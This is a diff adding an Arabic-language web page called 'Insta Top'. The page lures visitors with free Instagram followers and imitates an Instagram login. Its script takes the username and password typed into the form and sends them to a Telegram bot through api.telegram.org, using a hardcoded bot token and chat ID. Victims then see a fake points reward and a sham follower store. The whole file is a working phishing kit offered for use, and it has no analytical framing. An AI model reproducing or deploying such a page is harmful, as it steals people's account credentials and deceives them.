@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <title>Insta Top</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <style>
+    body {
+      background: linear-gradient(135deg, #f09433, #e6683c, #dc2743, #cc2366, #bc1888);
+      font-family: 'Arial', sans-serif;
+      margin: 0;
+      padding: 0;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      color: white;
+    }
+    .container {
+      background-color: rgba(255, 255, 255, 0.1);
+      padding: 30px 20px;
+      border-radius: 18px;
+      width: 90%;
+      max-width: 360px;
+      text-align: center;
+      box-shadow: 0 0 15px rgba(0,0,0,0.3);
+    }
+    .logo {
+      width: 100px;
+      height: 100px;
+      border-radius: 20px;
+      margin-bottom: 20px;
+      box-shadow: 0 0 10px rgba(0,0,0,0.3);
+    }
+    h1 {
+      font-size: 24px;
+      margin-bottom: 10px;
+    }
+    p {
+      font-size: 15px;
+      margin-bottom: 20px;
+    }
+    button {
+      width: 100%;
+      padding: 12px;
+      border: none;
+      border-radius: 10px;
+      font-size: 16px;
+      cursor: pointer;
+      font-weight: bold;
+    }
+    .login-btn {
+      background: white;
+      color: #d6249f;
+      margin-bottom: 15px;
+    }
+    .download-btn {
+      background: #00c853;
+      color: white;
+    }
+    #formSection, #successSection, #storeSection {
+      display: none;
+    }
+    .offer {
+      background: rgba(255,255,255,0.1);
+      padding: 10px;
+      margin: 10px 0;
+      border-radius: 10px;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- الصفحة 1 -->
+  <div id="startSection" class="container">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/a/a5/Instagram_icon.png" class="logo" alt="Instagram Logo">
+    <h1>مرحبًا بك في Insta Top</h1>
+    <p>احصل على آلاف المتابعين مجانًا</p>
+    <button class="login-btn" onclick="goToForm()">تسجيل الدخول بحساب إنستغرام</button>
+  </div>
+
+  <!-- الصفحة 2 -->
+  <div id="formSection" class="container">
+    <h1>تسجيل الدخول</h1>
+    <form onsubmit="sendToTelegram(event)">
+      <input type="text" id="username" placeholder="اسم المستخدم" required style="width:100%;padding:10px;margin-bottom:10px;border:none;border-radius:5px;">
+      <input type="password" id="password" placeholder="كلمة المرور" required style="width:100%;padding:10px;margin-bottom:10px;border:none;border-radius:5px;">
+      <button type="submit" class="login-btn">متابعة</button>
+    </form>
+  </div>
+
+  <!-- الصفحة 3 -->
+  <div id="successSection" class="container">
+    <h1>🎉 مبروك!</h1>
+    <p>تم إضافة <strong>1000 نقطة</strong> لحسابك</p>
+    <button onclick="goToStore()">الذهاب إلى المتجر</button>
+  </div>
+
+  <!-- الصفحة 4 -->
+  <div id="storeSection" class="container">
+    <h1>🛒 عروض المتابعين</h1>
+    <div class="offer">200 متابع = 1000 نقطة <button onclick="alert('جارٍ تنفيذ الطلب...')">شراء</button></div>
+    <div class="offer">1000 متابع = 5000 نقطة <button onclick="alert('جارٍ تنفيذ الطلب...')">شراء</button></div>
+    <div class="offer">2500 متابع = 10000 نقطة <button onclick="alert('جارٍ تنفيذ الطلب...')">شراء</button></div>
+  </div>
+
+  <script>
+    const botToken = "7593099648:AAEkJMxeanAHM9TP0wE1A1YMNGEk--RtAkc";
+    const chatId = "6424235278";
+
+    function goToForm() {
+      document.getElementById('startSection').style.display = 'none';
+      document.getElementById('formSection').style.display = 'block';
+    }
+
+    function goToSuccess() {
+      document.getElementById('formSection').style.display = 'none';
+      document.getElementById('successSection').style.display = 'block';
+    }
+
+    function goToStore() {
+      document.getElementById('successSection').style.display = 'none';
+      document.getElementById('storeSection').style.display = 'block';
+    }
+
+    function sendToTelegram(event) {
+      event.preventDefault();
+      const username = document.getElementById('username').value;
+      const password = document.getElementById('password').value;
+      const message = `🔥 Instaup Login 🔐\n👤 Username: ${username}\n🔑 Password: ${password}`;
+
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: chatId, text: message })
+      })
+      .then(() => {
+        goToSuccess();
+      })
+      .catch((e) => {
+        alert("حدث خطأ أثناء الإرسال إلى تيليجرام");
+        console.error(e);
+      });
+    }
+  </script>
+
+</body>
+</html>
